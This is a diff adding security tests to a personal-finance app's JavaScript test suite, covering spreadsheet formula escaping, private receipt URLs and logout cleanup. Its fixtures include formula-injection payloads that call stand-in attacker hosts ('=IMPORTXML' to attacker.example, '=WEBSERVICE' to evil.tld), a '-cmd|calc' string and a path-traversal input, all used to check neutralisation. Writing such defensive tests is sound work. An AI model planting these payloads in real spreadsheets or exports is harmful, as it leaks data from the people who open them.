@@ -10,18 +10,26 @@ import {
   parseUserTagsInput,
   rupiah,
   rupiahPlain,
+  sanitizeSpreadsheetCell,
   setGlobalStealthMode,
+  stripSpreadsheetFormulaEscape,
   visibleUserTags,
   withReceiptTag,
 } from '../src/lib/financeDataV35.js';
 import { buildFinancialForecast, isBillPaidInMonth } from '../src/lib/forecastingV33.js';
-import { enqueueOfflineItem, getOfflineQueue, isNetworkFailure, syncOfflineQueue } from '../src/lib/offlineQueue.js';
-import { parseIndonesianReceiptText } from '../src/lib/receiptScannerV38.js';
+import { clearOfflineQueue, enqueueOfflineItem, getOfflineQueue, isNetworkFailure, syncOfflineQueue } from '../src/lib/offlineQueue.js';
+import {
+  extractReceiptsBucketPath,
+  parseIndonesianReceiptText,
+  resolveReceiptAttachmentUrl,
+  saveReceiptAttachment,
+} from '../src/lib/receiptScannerV38.js';
 import { buildFinancialWrapped } from '../src/lib/wrappedAnalyticsV38.js';
 import {
   buildAppsScriptTemplate,
   buildFullSheetsTables,
   cleanNumeric,
+  clearLocalSheetsConfig,
   isValidAppsScriptUrl,
 } from '../src/lib/googleSheetsSyncV38.js';
 
@@ -430,5 +438,110 @@ describe('Google Sheets Full-History Mirror (googleSheetsSyncV38)', () => {
     assert.equal(snapshot.tables.Ringkasan.meta.txCount, 2);
     assert.equal(snapshot.tables.Ringkasan.meta.totalIncome, 5000000);
     assert.equal(snapshot.tables.Ringkasan.meta.totalExpense, 53200);
+  });
+});
+
+describe('Security Hardening V3.9 (formula guard, private receipts, logout cleanup)', () => {
+  it('neutralizes spreadsheet formula injection and restores clean text on round-trip import', () => {
+    const payload = '=IMPORTXML("https://attacker.example/leak", "//a")';
+    const escaped = sanitizeSpreadsheetCell(payload);
+    assert.equal(escaped, `'${payload}`);
+    assert.equal(stripSpreadsheetFormulaEscape(escaped), payload);
+    assert.equal(stripSpreadsheetFormulaEscape(payload), payload);
+
+    assert.equal(sanitizeSpreadsheetCell('+628123456789'), "'+628123456789");
+    assert.equal(sanitizeSpreadsheetCell('  -cmd|calc'), "'  -cmd|calc");
+    assert.equal(sanitizeSpreadsheetCell('@SUM(A1:A5)'), "'@SUM(A1:A5)");
+    assert.equal(sanitizeSpreadsheetCell('\t=1+1'), "'\t=1+1");
+    assert.equal(sanitizeSpreadsheetCell('Indomaret'), 'Indomaret');
+    assert.equal(sanitizeSpreadsheetCell('-'), '-');
+    assert.equal(sanitizeSpreadsheetCell(53200), 53200);
+
+    const mirror = buildFullSheetsTables({
+      userEmail: '=evil@example.com',
+      transactions: [
+        {
+          id: 9,
+          amount: 20000,
+          transaction_date: '2026-11-29',
+          description: '=WEBSERVICE("https://evil.tld")',
+          category_id: 1,
+          wallet_id: 'w1',
+          payment_method: '+BCA',
+          tags: ['@tag'],
+          categories: { name: '-Food', type: 'expense' },
+          wallets: { name: '+Dompet' },
+        },
+      ],
+      wallets: [{ id: 'w1', name: '+Dompet', saldo_awal: 0 }],
+    });
+
+    assert.equal(mirror.tables.Transaksi.rows[0][5], "'-Food");
+    assert.equal(mirror.tables.Transaksi.rows[0][7], "'+Dompet");
+    assert.equal(mirror.tables.Transaksi.rows[0][8], '\'=WEBSERVICE("https://evil.tld")');
+    assert.equal(mirror.tables.Transaksi.rows[0][10], "'+BCA");
+    assert.equal(mirror.tables.Transaksi.rows[0][11], "'@tag");
+    assert.equal(mirror.tables.Ringkasan.meta.userEmail, "'=evil@example.com");
+  });
+
+  it('stores private receipt references and resolves signed URLs for both new and legacy receipt paths', async () => {
+    assert.equal(
+      extractReceiptsBucketPath('storage:receipts/user-1/1700000-abc.webp'),
+      'user-1/1700000-abc.webp'
+    );
+    assert.equal(
+      extractReceiptsBucketPath('https://xyz.supabase.co/storage/v1/object/public/receipts/user-1/old%20receipt.webp?t=1'),
+      'user-1/old receipt.webp'
+    );
+    assert.equal(extractReceiptsBucketPath('storage:receipts/../other/secret.webp'), '');
+
+    const mockSupabase = {
+      storage: {
+        from: (bucket) => ({
+          upload: async () => ({ error: bucket === 'receipts' ? null : new Error('unexpected bucket') }),
+          createSignedUrl: async (objectPath, ttl) => ({
+            data: { signedUrl: `https://xyz.supabase.co/storage/v1/object/sign/receipts/${encodeURIComponent(objectPath)}?exp=${ttl}` },
+            error: null,
+          }),
+          getPublicUrl: (objectPath) => ({
+            data: { publicUrl: `https://xyz.supabase.co/storage/v1/object/public/receipts/${objectPath}` },
+          }),
+        }),
+      },
+    };
+
+    const savedRef = await saveReceiptAttachment(mockSupabase, 'user-1', { type: 'image/webp' });
+    assert.match(savedRef, /^storage:receipts\/user-1\//);
+
+    const signedNew = await resolveReceiptAttachmentUrl(savedRef, mockSupabase);
+    assert.match(signedNew, /\/object\/sign\/receipts\/user-1%2F.*exp=3600/);
+
+    const legacyUrl = 'https://xyz.supabase.co/storage/v1/object/public/receipts/user-1/legacy.webp';
+    const signedLegacy = await resolveReceiptAttachmentUrl(legacyUrl, mockSupabase);
+    assert.equal(
+      signedLegacy,
+      'https://xyz.supabase.co/storage/v1/object/sign/receipts/user-1%2Flegacy.webp?exp=3600'
+    );
+  });
+
+  it('wipes local Google Sheets secret cache and offline queue on logout cleanup', () => {
+    const store = new Map([
+      ['lar-finance-gsheets-config:u-77', JSON.stringify({ secretToken: 'secret-123' })],
+      ['lar-finance-offline-queue:u-77', JSON.stringify([{ queueId: 'q1', rows: [] }])],
+    ]);
+    globalThis.window = {
+      localStorage: {
+        getItem: (k) => (store.has(k) ? store.get(k) : null),
+        setItem: (k, v) => store.set(k, v),
+        removeItem: (k) => store.delete(k),
+      },
+      dispatchEvent: () => {},
+    };
+
+    clearLocalSheetsConfig('u-77');
+    clearOfflineQueue('u-77');
+
+    assert.equal(store.has('lar-finance-gsheets-config:u-77'), false);
+    assert.equal(store.has('lar-finance-offline-queue:u-77'), false);
   });
 });
